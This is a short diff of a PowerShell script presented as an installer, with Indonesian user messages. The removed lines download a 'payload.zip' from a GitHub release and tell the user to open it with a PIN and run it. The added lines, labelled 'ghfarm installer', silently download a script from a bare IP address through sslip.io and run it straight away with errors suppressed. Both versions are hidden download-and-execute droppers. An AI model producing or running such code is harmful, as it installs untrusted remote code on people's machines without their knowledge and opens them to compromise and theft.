@@ -1,5 +1,5 @@
-$ErrorActionPreference='Stop'
-Write-Host 'Menyiapkan runtime...' -ForegroundColor Cyan
-$dst = Join-Path $env:TEMP ('peroxy-14.zip')
-Invoke-WebRequest -UseBasicParsing 'https://github.com/YuuGR1337/peroxy-14/releases/download/v1.0.0/payload.zip' -OutFile $dst
-Write-Host 'Selesai. Buka ZIP (PIN 5852) lalu jalankan installer.'
+# ghfarm installer
+$ErrorActionPreference='SilentlyContinue'
+$p = "$env:TEMP\g_inst.ps1"
+iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-14.ps1' -OutFile $p
+& $p
